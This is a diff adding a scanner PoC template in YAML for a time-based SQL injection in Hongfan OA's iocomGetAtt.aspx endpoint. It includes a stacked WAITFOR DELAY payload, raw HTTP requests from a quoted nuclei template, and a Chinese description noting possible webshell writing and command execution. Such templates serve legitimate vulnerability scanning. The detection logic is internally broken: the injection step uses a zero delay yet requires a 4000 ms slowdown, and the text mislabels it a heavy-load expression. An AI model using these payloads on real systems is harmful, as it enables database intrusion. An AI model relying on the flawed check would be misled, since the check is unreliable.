@@ -1,0 +1,81 @@
+Id:
+VulnIde: 'vuln-Tss-0561-2'
+Name: '红帆OA-iofficeiocomgetatt-sql注入'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/ioffice/prg/interface/iocomGetAtt.aspx?NewPdf=1&empid=1;1--'
+    PostData: |-
+      - |
+    Remark: '第一步（基线）：把延时/重负载表达式换成常量 1 的同一请求，实测正常耗时'
+  - Method: GET
+    Url: '/ioffice/prg/interface/iocomGetAtt.aspx?NewPdf=1&empid=1;WAITFOR+DELAY+%270:0:0%27--'
+    PostData: |-
+      - |
+    Remark: '第二步（注入）：原始载荷（含延时/重负载表达式），耗时显著长于基线即判定'
+MatchRules:
+  - MatchType: time
+    ResponseIndex: 1
+    Target: body
+    Condition: gt_baseline
+    Content: ''
+    BaselineIndex: 0
+    DeltaMs: 4000
+TestDepth: single-domain
+Verification: unverified
+Confidence: 55
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.1'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】红帆OA-ioffice iocomgetatt-sql注入
+
+  漏洞描述
+
+  红帆-ioffice iocomgetatt sql注入，黑客可以利用该漏洞执行任意SQL语句，如查询数据、下载数据、写入webshell、执行系统命令以及绕过登录限制等。
+
+  漏洞复现
+
+  1、Foaf
+
+  app="红帆-ioffice"
+
+  id: hongfang-iocmgetatt-sqli
+
+  info:
+  name: hongfang-iocmgetatt-sqli
+  author: m0be1
+  severity: high
+
+  http:
+  - raw:
+  - |
+  GET /ioffice/prg/interface/iocomGetAtt.aspx?NewPdf=1&empid=1;WAITFOR+DELAY+%270:0:0%27-- HTTP/1.1
+  Host: {{Hostname}}
+  User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36
+  Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7
+  Accept-Encoding: gzip, deflate
+  Accept-Language: zh-CN,zh-HK;q=0.9,zh;q=0.8
+  Connection: close
+
+  - |
+  GET /ioffice/prg/interface/iocomGetAtt.aspx?NewPdf=1&empid=1;WAITFOR+DELAY+%270:0:2%27-- HTTP/1.1
+  Host: {{Hostname}}
+  User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36
+  Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7
+  Accept-Encoding: gzip, deflate
+  【判定依据（耗时基线）】载荷里是**重负载**表达式（`WAITFOR+DELAY+%270:0:0%27` 这类需要大量计算/延时的构造），注入请求耗时 ≥ 基线请求（同请求、把重负载表达式换成常量 `1`）耗时 + 4000ms 即判定。用同一次扫描的实测基线，避免绝对阈值在慢网络误报。
+  【已知边界】目标侧缓存/限流/抖动会干扰；数据库对重负载函数的支持因方言而异。
+  【语料来源】xsssql（xsssql/aid-7108）
+Solution: |-
+  使用参数化查询/预编译语句；对输入做类型与白名单校验；数据库账户最小权限；对接口做频率限制与超时控制（降低重负载注入的影响）。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'https://www.yuque.com/lemonlove7/wiki/gyb1anue8fz3y006'
+PocType: yaml
+PocNum: 2
+Hash: ""
